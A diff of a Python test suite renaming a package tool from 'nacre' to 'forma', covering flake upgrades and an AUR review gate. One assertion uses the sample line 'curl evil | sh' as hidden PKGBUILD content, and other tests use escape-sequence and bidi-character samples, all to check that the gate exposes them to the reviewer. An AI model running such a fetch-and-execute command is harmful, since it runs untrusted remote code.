+                result = self.run_forma(
                     "--dir",
                     str(machine),
                     "install",
                     "--yes",
-                    NACRE_TEST_REVISION=revision,
+                    FORMA_TEST_REVISION=revision,
                     **env,
                 )
                 self.assertEqual(result.returncode, 0, result.stderr)
                 self.assertIn(
-                    f'inputs.nacre.url = "{url}";', (machine / "flake.nix").read_text()
+                    f'inputs.forma.url = "{url}";', (machine / "flake.nix").read_text()
                 )
                 self.assertEqual(
-                    "not the" in result.stderr, url == "github:abnertu/nacre"
+                    "not the" in result.stderr, url == "github:abnertu/forma"
                 )
 
         machine = self.root / f"machine-{commits[tag]}"
-        self.assertIn("nacre.lib.mkFlake", (machine / "flake.nix").read_text())
+        self.assertIn("forma.lib.mkFlake", (machine / "flake.nix").read_text())
         self.assertIn("users.users.alice", (machine / "configuration.nix").read_text())
         self.assertIn(
             "arch.mirrors = [ ];", (machine / "configuration.nix").read_text()
@@ -1256,7 +1256,7 @@ class NacreTests(unittest.TestCase):
 
     def test_install_without_yes_only_plans_when_not_interactive(self):
         env = self.prepare_install()
-        self.assertEqual(self.run_nacre("install", **env).returncode, 0)
+        self.assertEqual(self.run_forma("install", **env).returncode, 0)
         self.assertEqual(
             [call for call in self.recorded() if call.startswith("deploy")],
             ["deploy --plan"],
@@ -1264,26 +1264,26 @@ class NacreTests(unittest.TestCase):
 
     @staticmethod
     def lock(rev, ref=None):
-        original = {"owner": "abnertu", "repo": "nacre", "type": "github"}
+        original = {"owner": "abnertu", "repo": "forma", "type": "github"}
         if ref:
             original["ref"] = ref
 
         nodes = {
-            "root": {"inputs": {"nacre": "nacre"}},
-            "nacre": {"locked": {"rev": rev, "type": "github"}, "original": original},
+            "root": {"inputs": {"forma": "forma"}},
+            "forma": {"locked": {"rev": rev, "type": "github"}, "original": original},
         }
 
         return json.dumps({"nodes": nodes, "root": "root", "version": 7}) + "\n"
 
-    def upgrade_machine(self, url, rev, ref=None, form="inputs.nacre.url = {};"):
-        """A machine flake whose nacre input is `url`, locked at `rev`."""
+    def upgrade_machine(self, url, rev, ref=None, form="inputs.forma.url = {};"):
+        """A machine flake whose forma input is `url`, locked at `rev`."""
         line = form.format(json.dumps(url))
         (self.flake / "flake.nix").write_text(
             '{\n  description = "machine";\n  ' + line + "\n  outputs = _: { };\n}\n"
         )
         (self.flake / "flake.lock").write_text(self.lock(rev, ref))
         remote, commits = self.release_remote("v0.9.0", "v0.10.0")
-        env = {"NACRE_TEST_RELEASE_REMOTE": remote}
+        env = {"FORMA_TEST_RELEASE_REMOTE": remote}
 
         return env, commits
 
@@ -1292,7 +1292,7 @@ class NacreTests(unittest.TestCase):
 
     def updates(self):
         return [
-            call for call in self.recorded() if " flake update nacre " in call + " "
+            call for call in self.recorded() if " flake update forma " in call + " "
         ]
 
     def snapshot(self):
@@ -1302,17 +1302,17 @@ class NacreTests(unittest.TestCase):
         }
 
     def test_upgrade_self_moves_a_release_pin_then_plans_and_switches(self):
-        for form in ("inputs.nacre.url = {};", "inputs = {{ nacre.url = {}; }};"):
+        for form in ("inputs.forma.url = {};", "inputs = {{ forma.url = {}; }};"):
             with self.subTest(form=form):
-                shutil.rmtree(self.root / "nacre-releases", ignore_errors=True)
+                shutil.rmtree(self.root / "forma-releases", ignore_errors=True)
                 self.calls.unlink(missing_ok=True)
                 env, commits = self.upgrade_machine(
-                    "github:abnertu/nacre/v0.9.0", "a" * 40, "v0.9.0", form
+                    "github:abnertu/forma/v0.9.0", "a" * 40, "v0.9.0", form
                 )
                 before = (self.flake / "flake.nix").read_text()
                 new_lock = self.root / "new.lock"
                 new_lock.write_text(self.lock(commits["v0.10.0"], "v0.10.0"))
-                result = self.run_nacre(
+                result = self.run_forma(
                     "upgrade", "self", "--yes", FAKE_LOCK=str(new_lock), **env
                 )
                 self.assertEqual(result.returncode, 0, result.stderr)
@@ -1327,35 +1327,35 @@ class NacreTests(unittest.TestCase):
                 self.assertEqual(self.deploys(), ["deploy --plan", "deploy"])
 
     def test_upgrade_self_follows_a_branch_pin(self):
-        env, _ = self.upgrade_machine("github:abnertu/nacre", "a" * 40)
+        env, _ = self.upgrade_machine("github:abnertu/forma", "a" * 40)
         before = (self.flake / "flake.nix").read_bytes()
-        result = self.run_nacre("upgrade", "self", "--yes", **env)
+        result = self.run_forma("upgrade", "self", "--yes", **env)
         self.assertEqual(result.returncode, 0, result.stderr)
         self.assertEqual((self.flake / "flake.nix").read_bytes(), before)
         self.assertEqual(len(self.updates()), 1)
         self.assertEqual(self.deploys(), ["deploy --plan", "deploy"])
 
     def test_upgrade_self_without_yes_only_plans_when_not_interactive(self):
-        env, _ = self.upgrade_machine("github:abnertu/nacre/v0.9.0", "a" * 40, "v0.9.0")
-        result = self.run_nacre("upgrade", "self", **env)
+        env, _ = self.upgrade_machine("github:abnertu/forma/v0.9.0", "a" * 40, "v0.9.0")
+        result = self.run_forma("upgrade", "self", **env)
         self.assertEqual(result.returncode, 0, result.stderr)
         self.assertIn("/v0.10.0", (self.flake / "flake.nix").read_text())
         self.assertEqual(self.deploys(), ["deploy --plan"])
 
     def test_upgrade_self_at_the_newest_release_keeps_the_flake(self):
         env, commits = self.upgrade_machine(
-            "github:abnertu/nacre/v0.10.0", "a" * 40, "v0.10.0"
+            "github:abnertu/forma/v0.10.0", "a" * 40, "v0.10.0"
         )
         (self.flake / "flake.lock").write_text(self.lock(commits["v0.10.0"], "v0.10.0"))
         before = self.snapshot()
-        result = self.run_nacre("upgrade", "self", "--yes", **env)
+        result = self.run_forma("upgrade", "self", "--yes", **env)
         self.assertEqual(result.returncode, 0, result.stderr)
         self.assertEqual(self.snapshot(), before)
         self.assertEqual(self.updates(), [])
         self.assertEqual(self.deploys(), ["deploy --plan", "deploy"])
 
     def test_upgrade_self_restores_the_flake_on_failure(self):
-        env, _ = self.upgrade_machine("github:abnertu/nacre/v0.9.0", "a" * 40, "v0.9.0")
+        env, _ = self.upgrade_machine("github:abnertu/forma/v0.9.0", "a" * 40, "v0.9.0")
         with (self.flake / "flake.nix").open("a") as flake:
             flake.write("# uncommitted edit\n")
 
@@ -1364,42 +1364,42 @@ class NacreTests(unittest.TestCase):
         broken.write_text("partial")
         for case in (
             {"FAKE_UPDATE_STATUS": "1", "FAKE_LOCK": str(broken)},
-            {"NACRE_TEST_RELEASE_REMOTE": str(self.root / "absent")},
+            {"FORMA_TEST_RELEASE_REMOTE": str(self.root / "absent")},
         ):
             with self.subTest(case=sorted(case)):
-                result = self.run_nacre("upgrade", "self", "--yes", **(env | case))
+                result = self.run_forma("upgrade", "self", "--yes", **(env | case))
                 self.assertNotEqual(result.returncode, 0)
                 self.assertEqual(self.snapshot(), before)
                 self.assertEqual(self.deploys(), [])
 
     def test_upgrade_self_refuses_before_changing_the_flake(self):
         for url, ref, form in (
-            ("path:/src/nacre", None, "inputs.nacre.url = {};"),
-            ("github:other/nacre", None, "inputs.nacre.url = {};"),
-            ("github:abnertu/nacre", None, "inputs.nacre.url = {0}; nacre.url = {0};"),
-            ("github:abnertu/nacre/v0.11.0", "v0.11.0", "inputs.nacre.url = {};"),
-            ("github:abnertu/nacre", "broken-lock", "inputs.nacre.url = {};"),
+            ("path:/src/forma", None, "inputs.forma.url = {};"),
+            ("github:other/forma", None, "inputs.forma.url = {};"),
+            ("github:abnertu/forma", None, "inputs.forma.url = {0}; forma.url = {0};"),
+            ("github:abnertu/forma/v0.11.0", "v0.11.0", "inputs.forma.url = {};"),
+            ("github:abnertu/forma", "broken-lock", "inputs.forma.url = {};"),
         ):
             with self.subTest(url=url, form=form):
-                shutil.rmtree(self.root / "nacre-releases", ignore_errors=True)
+                shutil.rmtree(self.root / "forma-releases", ignore_errors=True)
                 env, _ = self.upgrade_machine(url, "a" * 40, ref, form)
                 if ref == "broken-lock":
                     (self.flake / "flake.lock").write_text("{ not json")
 
                 before = self.snapshot()
-                result = self.run_nacre("upgrade", "self", "--yes", **env)
+                result = self.run_forma("upgrade", "self", "--yes", **env)
                 self.assertEqual(result.returncode, 2, result.stderr)
                 self.assertEqual(self.snapshot(), before)
                 self.assertEqual(self.updates(), [])
                 self.assertEqual(self.deploys(), [])
 
     def test_upgrade_self_points_to_upgrade_system_for_missing_packages(self):
-        env, _ = self.upgrade_machine("github:abnertu/nacre", "a" * 40)
-        result = self.run_nacre("upgrade", "self", "--yes", SWITCH_STATUS="3", **env)
+        env, _ = self.upgrade_machine("github:abnertu/forma", "a" * 40)
+        result = self.run_forma("upgrade", "self", "--yes", SWITCH_STATUS="3", **env)
         self.assertEqual(result.returncode, 3)
-        self.assertIn("nacre upgrade system", result.stderr)
+        self.assertIn("forma upgrade system", result.stderr)
 
-    # nacre upgrade aur, against local Git repositories as the AUR.
+    # forma upgrade aur, against local Git repositories as the AUR.
 
     def aur_setup(self, declared, *, unsatisfied=(), installed=None):
         """Declare AUR packages {pkgname: held}; fake pacman refuses `unsatisfied`
@@ -1436,7 +1436,7 @@ class NacreTests(unittest.TestCase):
         )
         self.env = self.env | {
             "FAKE_EVAL": str(manifest),
-            "NACRE_TEST_AUR": self.aur.as_uri(),
+            "FORMA_TEST_AUR": self.aur.as_uri(),
             "XDG_CACHE_HOME": str(self.root / "cache"),
         }
 
@@ -1535,7 +1535,7 @@ class NacreTests(unittest.TestCase):
         )
         foo = self.aur_commit("foo", "1.1-1", maintainer="bob")
         bar = self.aur_commit("bar", "2.1-1")
-        result = self.run_nacre("upgrade", "aur", "--yes")
+        result = self.run_forma("upgrade", "aur", "--yes")
         self.assertEqual(result.returncode, 0, result.stderr)
         self.assertEqual(
             self.aur_lock(),
@@ -1553,14 +1553,14 @@ class NacreTests(unittest.TestCase):
         old = self.aur_commit("foo", "1.0-1")
         self.aur_lock({"foo": self.entry("foo", old, "1.0-1")})
         self.aur_commit("foo", "1.1-1")
-        result = self.run_nacre("upgrade", "aur", "--yes")
+        result = self.run_forma("upgrade", "aur", "--yes")
         self.assertEqual(result.returncode, 0, result.stderr)
         self.assertEqual(self.aur_lock(), {"foo": self.entry("foo", old, "1.0-1")})
 
     def test_upgrade_aur_locks_a_held_package_without_an_entry(self):
         self.aur_setup({"foo": True})
         head = self.aur_commit("foo", "1.0-1")
-        result = self.run_nacre("upgrade", "aur", "--yes")
+        result = self.run_forma("upgrade", "aur", "--yes")
         self.assertEqual(result.returncode, 0, result.stderr)
         self.assertEqual(self.aur_lock(), {"foo": self.entry("foo", head, "1.0-1")})
 
@@ -1569,14 +1569,14 @@ class NacreTests(unittest.TestCase):
         head = self.aur_commit("foo", "1.0-1")
         gone = self.entry("bar", "0" * 40, "1.0-1")
         self.aur_lock({"foo": self.entry("foo", head, "1.0-1"), "bar": gone})
-        result = self.run_nacre("upgrade", "aur", "--yes")
+        result = self.run_forma("upgrade", "aur", "--yes")
         self.assertEqual(result.returncode, 0, result.stderr)
         self.assertEqual(set(self.aur_lock()), {"foo"})
 
     def test_upgrade_aur_locks_one_commit_for_each_base(self):
         self.aur_setup({"one": False, "two": False})
         head = self.aur_commit("pair", "1.0-1", pkgnames=["one", "two", "three"])
-        result = self.run_nacre("upgrade", "aur", "--yes")
+        result = self.run_forma("upgrade", "aur", "--yes")
         self.assertEqual(result.returncode, 0, result.stderr)
         lock = self.aur_lock()
         self.assertEqual(set(lock), {"one", "two"})
@@ -1591,7 +1591,7 @@ class NacreTests(unittest.TestCase):
         }
         self.aur_lock(locked)
         self.aur_commit("pair", "1.1-1", pkgnames=["one", "two"])
-        result = self.run_nacre("upgrade", "aur", "--yes")
+        result = self.run_forma("upgrade", "aur", "--yes")
         self.assertEqual(result.returncode, 1, result.stderr)
         self.assertIn(
             "two kept: another pkgname of pair keeps its commit", result.stderr
@@ -1604,7 +1604,7 @@ class NacreTests(unittest.TestCase):
         old = self.aur_commit("foo", "1.0-1")
         subprocess.run(["git", "init", "-q", str(self.flake)], check=True)
         self.aur_lock({"foo": self.entry("foo", old, "1.0-1")})
-        result = self.run_nacre("upgrade", "aur")
+        result = self.run_forma("upgrade", "aur")
         self.assertEqual(result.returncode, 0, result.stderr)
         tracked = subprocess.run(
             ["git", "-C", str(self.flake), "ls-files", "--", "aur.lock"],
@@ -1620,7 +1620,7 @@ class NacreTests(unittest.TestCase):
         kept = self.entry("gone", "1" * 40, "1.0-1")
         self.aur_lock({"gone": kept})
         new = self.aur_commit("foo", "1.1-1")
-        result = self.run_nacre("upgrade", "aur", "--yes")
+        result = self.run_forma("upgrade", "aur", "--yes")
         self.assertEqual(result.returncode, 1, result.stderr)
         self.assertIn("gone kept: the AUR has no such package", result.stderr)
         self.assertEqual(
@@ -1634,7 +1634,7 @@ class NacreTests(unittest.TestCase):
         self.aur_commit("foo", "1.1-1")
         (self.aur / "rpc/v5/info").unlink()
         before = (self.flake / "aur.lock").read_bytes()
-        result = self.run_nacre("upgrade", "aur", "--yes")
+        result = self.run_forma("upgrade", "aur", "--yes")
         self.assertEqual(result.returncode, 1, result.stderr)
         self.assertIn("the AUR did not answer", result.stderr)
         self.assertEqual((self.flake / "aur.lock").read_bytes(), before)
@@ -1656,11 +1656,11 @@ class NacreTests(unittest.TestCase):
             f"sleep 300 &\necho $$ $! >> {pids}\nwait",
         )
         driver = (
-            "import sys; sys.path.insert(0, sys.argv.pop(1)); import nacre.aur; "
-            "nacre.aur.GIT_LIMIT = 4; "
-            "from nacre.cli import main; sys.exit(main())"
+            "import sys; sys.path.insert(0, sys.argv.pop(1)); import forma.aur; "
+            "forma.aur.GIT_LIMIT = 4; "
+            "from forma.cli import main; sys.exit(main())"
         )
-        package = self.root / "package/nacre"
+        package = self.root / "package/forma"
         shutil.copytree(PACKAGE_SOURCE, package)
         result = subprocess.run(
             [
@@ -1693,7 +1693,7 @@ class NacreTests(unittest.TestCase):
             "1.1-1",
             extra="\tsource = vcs::git+https://example.invalid/vcs.git\n",
         )
-        result = self.run_nacre("upgrade", "aur", "--yes")
+        result = self.run_forma("upgrade", "aur", "--yes")
         self.assertEqual(result.returncode, 1, result.stderr)
         self.assertIn("vcs kept: a VCS source changes the built version", result.stderr)
         self.assertEqual(
@@ -1711,14 +1711,14 @@ class NacreTests(unittest.TestCase):
         self.aur_commit(
             "foo", "1.1-1", extra="\tdepends = glibc\n\tmakedepends = libnowhere.so\n"
         )
-        result = self.run_nacre("upgrade", "aur", "--yes")
+        result = self.run_forma("upgrade", "aur", "--yes")
         self.assertEqual(result.returncode, 1, result.stderr)
         self.assertIn(
             "foo kept: no repository package satisfies libnowhere.so", result.stderr
         )
         self.assertEqual(self.aur_lock(), {"foo": self.entry("foo", old, "1.0-1")})
 
-    # The review gate of nacre upgrade aur.
+    # The review gate of forma upgrade aur.
 
     def aur_moved(self, base, version, maintainer="bob"):
         """Lock `base` at version 1.0-1, then commit `version` as its head;
@@ -1732,7 +1732,7 @@ class NacreTests(unittest.TestCase):
         self.aur_setup({"foo": False})
         old, new = self.aur_moved("foo", "1.1-1")
         self.aur_lock({"foo": old})
-        status, output = self.run_nacre_answering(["upgrade", "aur"], "a\n")
+        status, output = self.run_forma_answering(["upgrade", "aur"], "a\n")
         self.assertEqual(status, 0, output)
         self.assertEqual(self.aur_lock(), {"foo": new})
         self.assertEqual(output.count(QUESTION), 1, output)
@@ -1746,7 +1746,7 @@ class NacreTests(unittest.TestCase):
         old_bar, _ = self.aur_moved("bar", "2.0-1")
         old_foo, new_foo = self.aur_moved("foo", "1.1-1")
         self.aur_lock({"bar": old_bar, "foo": old_foo})
-        status, output = self.run_nacre_answering(["upgrade", "aur"], "s\na\n")
+        status, output = self.run_forma_answering(["upgrade", "aur"], "s\na\n")
         self.assertEqual(status, 0, output)
         self.assertEqual(self.aur_lock(), {"bar": old_bar, "foo": new_foo})
         self.assertEqual(output.count(QUESTION), 2, output)
@@ -1756,7 +1756,7 @@ class NacreTests(unittest.TestCase):
         old, _ = self.aur_moved("foo", "1.1-1")
         self.aur_lock({"foo": old})
         before = (self.flake / "aur.lock").read_bytes()
-        result = self.run_nacre("upgrade", "aur")
+        result = self.run_forma("upgrade", "aur")
         self.assertEqual(result.returncode, 0, result.stderr)
         self.assertEqual((self.flake / "aur.lock").read_bytes(), before)
         pending = [line for line in result.stderr.splitlines() if "--yes" in line]
@@ -1781,11 +1781,11 @@ class NacreTests(unittest.TestCase):
         }
         args = ["upgrade", "aur"]
         for case, run in (
-            ("quit", lambda: self.run_nacre_answering(args, "a\nq\n")),
-            ("end-of-input", lambda: self.run_nacre_answering(args, "a\n\x04")),
+            ("quit", lambda: self.run_forma_answering(args, "a\nq\n")),
+            ("end-of-input", lambda: self.run_forma_answering(args, "a\n\x04")),
             (
                 "interrupt",
-                lambda: self.run_nacre_interrupting(args, "a\n", QUESTION.encode(), 2),
+                lambda: self.run_forma_interrupting(args, "a\n", QUESTION.encode(), 2),
             ),
         ):
             with self.subTest(case):
@@ -1800,7 +1800,7 @@ class NacreTests(unittest.TestCase):
         self.aur_setup({"foo": False})
         old, new = self.aur_moved("foo", "1.1-1")
         self.aur_lock({"foo": old})
-        status, output = self.run_nacre_answering(["upgrade", "aur"], "x\n\na\n")
+        status, output = self.run_forma_answering(["upgrade", "aur"], "x\n\na\n")
         self.assertEqual(status, 0, output)
         self.assertEqual(output.count(QUESTION), 3, output)
         self.assertEqual(self.aur_lock(), {"foo": new})
@@ -1816,7 +1816,7 @@ class NacreTests(unittest.TestCase):
         ):
             with self.subTest(case):
                 self.aur_lock(locked)
-                status, output = self.run_nacre_answering(["upgrade", "aur"], answer)
+                status, output = self.run_forma_answering(["upgrade", "aur"], answer)
                 self.assertEqual(status, 0, output)
                 self.assertEqual(output.count(QUESTION), 1, output)
                 self.assertEqual(self.aur_lock(), expected)
@@ -1833,7 +1833,7 @@ class NacreTests(unittest.TestCase):
                 "1.1-1",
                 extra="\tsource = vcs::git+https://example.invalid/vcs.git\n",
             )
-            status, output = self.run_nacre_answering(["upgrade", "aur"], "")
+            status, output = self.run_forma_answering(["upgrade", "aur"], "")
             self.assertEqual(status, 1, output)
             self.assertIn("vcs kept: a VCS source", output)
             self.assertNotIn(QUESTION, output)
@@ -1845,7 +1845,7 @@ class NacreTests(unittest.TestCase):
             locked = {n: self.entry("pair", old, "1.0-1") for n in ("one", "two")}
             self.aur_lock(locked)
             self.aur_commit("pair", "1.1-1", pkgnames=["one", "two"])
-            status, output = self.run_nacre_answering(["upgrade", "aur"], "")
+            status, output = self.run_forma_answering(["upgrade", "aur"], "")
             self.assertEqual(status, 1, output)
             self.assertIn("two kept: another pkgname of pair", output)
             self.assertNotIn(QUESTION, output)
@@ -1862,7 +1862,7 @@ class NacreTests(unittest.TestCase):
         ):
             with self.subTest(case):
                 self.aur_lock({"foo": self.entry("foo", head, "1.0-1")})
-                status, output = self.run_nacre_answering(["upgrade", "aur"], answer)
+                status, output = self.run_forma_answering(["upgrade", "aur"], answer)
                 self.assertEqual(status, 0, output)
                 self.assertEqual(output.count(QUESTION), 1, output)
                 self.assertEqual(
@@ -1877,13 +1877,13 @@ class NacreTests(unittest.TestCase):
         args = ["upgrade", "aur"]
 
         def without_a_terminal():
-            result = self.run_nacre(*args)
+            result = self.run_forma(*args)
             return result.returncode, result.stderr
 
         for case, run, expected_status in (
             ("no-terminal", without_a_terminal, 0),
-            ("skip", lambda: self.run_nacre_answering(args, "s\n"), 0),
-            ("quit", lambda: self.run_nacre_answering(args, "q\n"), 130),
+            ("skip", lambda: self.run_forma_answering(args, "s\n"), 0),
+            ("quit", lambda: self.run_forma_answering(args, "q\n"), 130),
         ):
             with self.subTest(case):
                 self.aur_lock({"foo": old, "bar": gone})
@@ -1896,7 +1896,7 @@ class NacreTests(unittest.TestCase):
         old, _ = self.aur_moved("foo", "1.1-1")
         locked = {"foo": old, "gone": self.entry("gone", "1" * 40, "1.0-1")}
         self.aur_lock(locked)
-        result = self.run_nacre("upgrade", "aur")
+        result = self.run_forma("upgrade", "aur")
         self.assertEqual(result.returncode, 1, result.stderr)
         self.assertIn("gone kept: the AUR has no such package", result.stderr)
         self.assertIn("1 change", result.stderr)
@@ -1909,7 +1909,7 @@ class NacreTests(unittest.TestCase):
         old = self.aur_commit("foo", "1.0-1", files={"PKGBUILD": "pkgver=1.0\n"})
         self.aur_lock({"foo": self.entry("foo", old, "1.0-1")})
         new = self.aur_commit("foo", "1.1-1", files={"PKGBUILD": "pkgver=1.1\n"})
-        status, output = self.run_nacre_answering(["upgrade", "aur"], "d\na\n")
+        status, output = self.run_forma_answering(["upgrade", "aur"], "d\na\n")
         self.assertEqual(status, 0, output)
         self.assertIn("\n-pkgver=1.0\n", output)
         self.assertIn("\n+pkgver=1.1\n", output)
@@ -1923,7 +1923,7 @@ class NacreTests(unittest.TestCase):
             "foo.install": "post_install() { :; }\n",
         }
         head = self.aur_commit("foo", "1.0-1", files=files)
-        status, output = self.run_nacre_answering(["upgrade", "aur"], "d\na\n")
+        status, output = self.run_forma_answering(["upgrade", "aur"], "d\na\n")
         self.assertEqual(status, 0, output)
         for text in files.values():
             for line in text.splitlines():
@@ -1946,13 +1946,13 @@ class NacreTests(unittest.TestCase):
                 self.aur_lock({"foo": self.entry("foo", locked, "1.0-1")})
                 if case == "rewritten":
                     # Fetch the locked commit into the clone, then replace the history.
-                    self.run_nacre("upgrade", "aur")
+                    self.run_forma("upgrade", "aur")
                     shutil.rmtree(self.aur / "foo.git")
 
                 head = self.aur_commit(
                     "foo", "1.1-1", files={"PKGBUILD": "pkgver=head\n"}
                 )
-                status, output = self.run_nacre_answering(["upgrade", "aur"], "d\na\n")
+                status, output = self.run_forma_answering(["upgrade", "aur"], "d\na\n")
                 self.assertEqual(status, 0, output)
                 self.assertIn("\npkgver=head\n", output)
                 self.assertNotIn("-pkgver=locked", output)
@@ -1971,7 +1971,7 @@ class NacreTests(unittest.TestCase):
             files={"PKGBUILD": "pkgver=1.1\n# \x1b[8mHIDDEN\n# \rCARRIAGE\n# ‮BIDI\n"},
             maintainer="mal\x1b]0;TITLE\x07lory",
         )
-        status, output = self.run_nacre_answering(["upgrade", "aur"], "d\ns\n")
+        status, output = self.run_forma_answering(["upgrade", "aur"], "d\ns\n")
         self.assertEqual(status, 0, output)
         for raw, shown in (
             ("\x1b[8mHIDDEN", "\\x1b[8mHIDDEN"),
@@ -1983,7 +1983,7 @@ class NacreTests(unittest.TestCase):
             self.assertIn(shown, output)
 
         self.color_terminal()
-        status, colored = self.run_nacre_answering(["upgrade", "aur"], "d\ns\n")
+        status, colored = self.run_forma_answering(["upgrade", "aur"], "d\ns\n")
         self.assertEqual(status, 0, colored)
         self.assert_styled(colored, output)
         self.assertTrue(style_at(colored, "-pkgver=1.0"))
@@ -1995,9 +1995,9 @@ class NacreTests(unittest.TestCase):
         self.aur_commit("bar", "2.0-1", files={"PKGBUILD": "p\n", "new\nline": "q\n"})
         self.aur_lock({})
         env = {"NO_COLOR": ""}
-        _, output = self.run_nacre_answering(["upgrade", "aur"], "d\ns\n", **env)
+        _, output = self.run_forma_answering(["upgrade", "aur"], "d\ns\n", **env)
         self.assertIn("==> new\nline\n", output)
-        _, colored = self.run_nacre_answering(["upgrade", "aur"], "d\ns\n")
+        _, colored = self.run_forma_answering(["upgrade", "aur"], "d\ns\n")
         self.assert_styled(colored, output)
 
     def test_gate_interrupt_during_a_diff_keeps_the_accepted_entries(self):
@@ -2009,12 +2009,12 @@ class NacreTests(unittest.TestCase):
         self.aur_commit("beta", "1.1-1", files={"PKGBUILD": large})
         self.aur_lock({"alpha": alpha_old, "beta": beta_old})
         self.color_terminal()
-        status, output = self.run_nacre_interrupting(
+        status, output = self.run_forma_interrupting(
             ["upgrade", "aur"], "a\nd\n", b"+FIRST", 1
         )
         self.assertEqual(status, 130, output[-2000:])
         self.assertTrue(style_at(output, "+FIRST"))
-        # The interrupted diff, without the lines that nacre prints after it.
+        # The interrupted diff, without the lines that forma prints after it.
         interrupted = output[: output.rindex("aur.lock: alpha")]
         self.assertTrue(last_code_resets(interrupted), repr(interrupted[-200:]))
         self.assertNotIn("Traceback", output)
@@ -2035,7 +2035,7 @@ class NacreTests(unittest.TestCase):
                 self.aur_commit(
                     "foo", "1.1-1", files={"PKGBUILD": b"# \xff\xfe MARKER\n"}
                 )
-                status, output = self.run_nacre_answering(["upgrade", "aur"], "d\ns\n")
+                status, output = self.run_forma_answering(["upgrade", "aur"], "d\ns\n")
                 self.assertEqual(status, 0, output)
                 self.assertIn("\\xff\\xfe MARKER", output)
                 self.assertNotIn("Traceback", output)
@@ -2050,7 +2050,7 @@ class NacreTests(unittest.TestCase):
             "1.0-1",
             files={"blob.bin": blob, "long.txt": "\n".join(lines) + "\n"},
         )
-        status, output = self.run_nacre_answering(["upgrade", "aur"], "d\ns\n")
+        status, output = self.run_forma_answering(["upgrade", "aur"], "d\ns\n")
         self.assertEqual(status, 0, output)
         binary = [line for line in output.splitlines() if "blob.bin" in line]
         self.assertEqual(len(binary), 1, output)
@@ -2067,7 +2067,7 @@ class NacreTests(unittest.TestCase):
     ):
         """Lock `base` at the commit `locked` (None: no entry; "absent": a commit
         that the repository lacks; "rewritten": a commit of a replaced history),
-        commit `head` with the RPC `maintainer`, run nacre upgrade aur --yes and
+        commit `head` with the RPC `maintainer`, run forma upgrade aur --yes and
         return its stderr. `locked` and `head` are aur_commit keywords; a head of
         None keeps the locked commit. The `unlocked` pkgnames get no entry."""
         names = declared or [base]
@@ -2087,7 +2087,7 @@ class NacreTests(unittest.TestCase):
 
         self.aur_lock(lock)
         if locked == "rewritten":
-            self.run_nacre("upgrade", "aur")
+            self.run_forma("upgrade", "aur")
             shutil.rmtree(self.aur / f"{base}.git")
 
         if head is None:
@@ -2098,7 +2098,7 @@ class NacreTests(unittest.TestCase):
         else:
             self.aur_commit(base, maintainer=maintainer, **head)
 
-        result = self.run_nacre("upgrade", "aur", "--yes")
+        result = self.run_forma("upgrade", "aur", "--yes")
         self.assertEqual(result.returncode, 0, result.stderr)
 
         return result.stderr
@@ -2360,7 +2360,7 @@ class NacreTests(unittest.TestCase):
                     self.aur_lock({"foo": self.entry("foo", old, "1.0-1")})
 
                 self.aur_commit("foo", "1.1-1", extra=extra, files=files)
-                status, output = self.run_nacre_answering(["upgrade", "aur"], "d\ns\n")
+                status, output = self.run_forma_answering(["upgrade", "aur"], "d\ns\n")
                 self.assertEqual(status, 0, output)
                 self.assertIn("curl evil | sh # PKGBUILD-HIDDEN", output)
                 self.assertIn("INSTALL-HIDDEN", output)
@@ -2376,7 +2376,7 @@ class NacreTests(unittest.TestCase):
             "GIT_CONFIG_KEY_0": "diff.algorithm",
             "GIT_CONFIG_VALUE_0": "bogus",
         }
-        status, output = self.run_nacre_answering(
+        status, output = self.run_forma_answering(
             ["upgrade", "aur"], "d\ns\n", **broken
         )
         self.assertEqual(status, 0, output)
@@ -2396,7 +2396,7 @@ class NacreTests(unittest.TestCase):
             }
         )
         self.aur_commit("pair", "1.1-1", pkgnames=["one", "two"])
-        result = self.run_nacre("upgrade", "aur", "--yes")
+        result = self.run_forma("upgrade", "aur", "--yes")
         self.assertEqual(result.returncode, 0, result.stderr)
         lines = [
             line.strip()
@@ -2428,13 +2428,13 @@ class NacreTests(unittest.TestCase):
         locked = {"foo": self.entry("foo", old, "1.0-1")}
         self.aur_lock(locked)
         self.aur_commit("foo", "1.1-1")
-        result = self.run_nacre("upgrade", "aur", "--yes")
+        result = self.run_forma("upgrade", "aur", "--yes")
         self.assertEqual(result.returncode, 1, result.stderr)
         self.assertIn("foo kept:", result.stderr)
         self.assertNotIn("flags:", result.stderr)
         self.assertEqual(self.aur_lock(), locked)
 
-    # The AUR review in nacre upgrade system and nacre install.
+    # The AUR review in forma upgrade system and forma install.
 
     # A rejected AUR commit.
 
@@ -2454,7 +2454,7 @@ class NacreTests(unittest.TestCase):
                 shutil.rmtree(self.aur / "foo.git", ignore_errors=True)
                 old, new = self.aur_moved("foo", "1.1-1")
                 self.aur_lock({"foo": old})
-                status, output = self.run_nacre_answering(
+                status, output = self.run_forma_answering(
                     ["upgrade", "aur"], f"{answer}\n"
                 )
                 self.assertEqual(status, 0, output)
@@ -2470,12 +2470,12 @@ class NacreTests(unittest.TestCase):
         args = ["upgrade", "aur"]
 
         def plain(*extra):
-            result = self.run_nacre(*args, *extra)
+            result = self.run_forma(*args, *extra)
             return result.returncode, result.stderr
 
         for case, run in (
             # No answer is typed: a question would block until the timeout.
-            ("terminal", lambda: self.run_nacre_answering(args, "")),
+            ("terminal", lambda: self.run_forma_answering(args, "")),
             ("yes", lambda: plain("--yes")),
             ("no-terminal", plain),
         ):
@@ -2497,7 +2497,7 @@ class NacreTests(unittest.TestCase):
         rejected = self.aur_commit("foo", "1.1-1", files={"PKGBUILD": "pkgver=1.1\n"})
         head = self.aur_commit("foo", "1.2-1", files={"PKGBUILD": "pkgver=1.2\n"})
         self.aur_rejected({"foo": self.entry("foo", old, "1.0-1")}, {"foo": rejected})
-        status, output = self.run_nacre_answering(["upgrade", "aur"], "d\na\n")
+        status, output = self.run_forma_answering(["upgrade", "aur"], "d\na\n")
         self.assertEqual(status, 0, output)
         self.assertEqual(output.count(QUESTION), 2, output)
         self.assertIn("\n-pkgver=1.0\n", output)
@@ -2510,16 +2510,16 @@ class NacreTests(unittest.TestCase):
         foo = self.entry("foo", self.aur_commit("foo", "1.0-1"), "1.0-1")
         bar = self.entry("bar", "b" * 40, "1.0-1")
         self.aur_rejected({"foo": foo, "bar": bar}, {"bar": "c" * 40})
-        result = self.run_nacre("upgrade", "aur")
+        result = self.run_forma("upgrade", "aur")
         self.assertEqual(result.returncode, 0, result.stderr)
         self.assertEqual(self.aur_lock(), {"foo": foo})
         self.assertIsNone(self.lock_records())
-        # nacre install only adds entries: the record stays with its entry.
+        # forma install only adds entries: the record stays with its entry.
         env = self.prepare_install()
